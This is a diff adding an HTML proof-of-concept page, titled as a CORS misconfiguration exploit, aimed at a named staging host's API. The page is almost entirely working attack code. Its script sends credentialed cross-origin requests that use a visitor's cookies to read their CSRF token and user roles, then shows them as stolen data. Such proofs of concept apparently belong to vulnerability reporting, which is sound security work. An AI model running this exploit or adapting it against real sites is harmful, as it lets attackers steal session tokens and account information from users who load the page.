@@ -1,0 +1,36 @@
+<!DOCTYPE html>
+<html>
+<head><title>CORS PoC</title></head>
+<body>
+<h1>CORS Misconfiguration Exploit</h1>
+<div id="result"></div>
+
+<script>
+// Attempt to steal CSRF token
+fetch('https://staging.mycasavi.com/api/v1/csrf', {
+    method: 'GET',
+    credentials: 'include'  // Include victim's cookies
+})
+.then(response => response.json())
+.then(data => {
+    document.getElementById('result').innerHTML = 
+        '<h2>Exploit Successful!</h2>' +
+        '<p>Stolen CSRF Token: ' + data.csrfToken + '</p>';
+    
+    // Demonstrate further exploitation
+    return fetch('https://staging.mycasavi.com/api/v1/roles', {
+        credentials: 'include'
+    });
+})
+.then(response => response.json())
+.then(data => {
+    document.getElementById('result').innerHTML += 
+        '<p>User Roles: ' + JSON.stringify(data) + '</p>';
+})
+.catch(err => {
+    document.getElementById('result').innerHTML = 
+        '<p>Error: ' + err + '</p>';
+});
+</script>
+</body>
+</html>
